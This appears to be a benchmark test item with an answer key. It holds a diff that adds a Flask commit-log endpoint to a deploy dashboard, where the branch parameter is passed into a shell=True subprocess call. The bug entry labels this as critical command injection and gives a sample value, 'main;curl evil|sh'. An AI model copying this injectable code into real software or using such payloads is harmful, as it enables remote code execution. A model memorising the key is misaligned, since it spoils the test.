@@ -1,0 +1,112 @@
+id = "py-cmdi-001"
+language = "python"
+kind = "bug"
+title = "Show recent commits for a branch in the deploy dashboard"
+description = "Adds `commit_log()` and a GET /deploy/commits?branch=... endpoint so the dashboard can list the last N commits of the branch about to be deployed."
+
+[[files]]
+path = "deploy/repo_tools.py"
+base = '''
+"""Small helpers around the checked-out deploy repository."""
+import subprocess
+from pathlib import Path
+
+REPO_DIR = Path("/srv/deploy/repo")
+
+
+def current_branch() -> str:
+    """Return the branch currently checked out in the deploy repo."""
+    out = subprocess.run(
+        ["git", "-C", str(REPO_DIR), "rev-parse", "--abbrev-ref", "HEAD"],
+        capture_output=True,
+        text=True,
+        check=True,
+        timeout=10,
+    )
+    return out.stdout.strip()
+'''
+head = '''
+"""Small helpers around the checked-out deploy repository."""
+import subprocess
+from pathlib import Path
+
+REPO_DIR = Path("/srv/deploy/repo")
+
+
+def current_branch() -> str:
+    """Return the branch currently checked out in the deploy repo."""
+    out = subprocess.run(
+        ["git", "-C", str(REPO_DIR), "rev-parse", "--abbrev-ref", "HEAD"],
+        capture_output=True,
+        text=True,
+        check=True,
+        timeout=10,
+    )
+    return out.stdout.strip()
+
+
+def commit_log(branch: str, limit: int = 20) -> list[str]:
+    """Return up to `limit` one-line commit summaries for `branch`."""
+    out = subprocess.run(
+        f"git -C {REPO_DIR} log --oneline -n {limit} {branch}",
+        shell=True,
+        capture_output=True,
+        text=True,
+        check=True,
+        timeout=10,
+    )
+    return out.stdout.splitlines()
+'''
+
+[[files]]
+path = "deploy/views.py"
+base = '''
+"""Deploy dashboard endpoints."""
+from flask import Blueprint, jsonify
+
+from deploy.auth import require_login
+from deploy.repo_tools import current_branch
+
+bp = Blueprint("deploy", __name__, url_prefix="/deploy")
+
+
+@bp.get("/status")
+@require_login
+def status():
+    return jsonify({"branch": current_branch()})
+'''
+head = '''
+"""Deploy dashboard endpoints."""
+import subprocess
+
+from flask import Blueprint, abort, jsonify, request
+
+from deploy.auth import require_login
+from deploy.repo_tools import commit_log, current_branch
+
+bp = Blueprint("deploy", __name__, url_prefix="/deploy")
+
+
+@bp.get("/status")
+@require_login
+def status():
+    return jsonify({"branch": current_branch()})
+
+
+@bp.get("/commits")
+@require_login
+def commits():
+    branch = request.args.get("branch", "main")
+    limit = min(request.args.get("limit", 20, type=int), 100)
+    try:
+        return jsonify({"branch": branch, "commits": commit_log(branch, limit)})
+    except subprocess.CalledProcessError:
+        abort(404)
+'''
+
+[[bugs]]
+path = "deploy/repo_tools.py"
+line_contains = "log --oneline -n {limit} {branch}"
+categories = ["injection"]
+severity = "critical"
+summary = "The user-supplied branch name is interpolated into a shell command run with shell=True, allowing OS command injection (e.g. branch=main;curl evil|sh)."
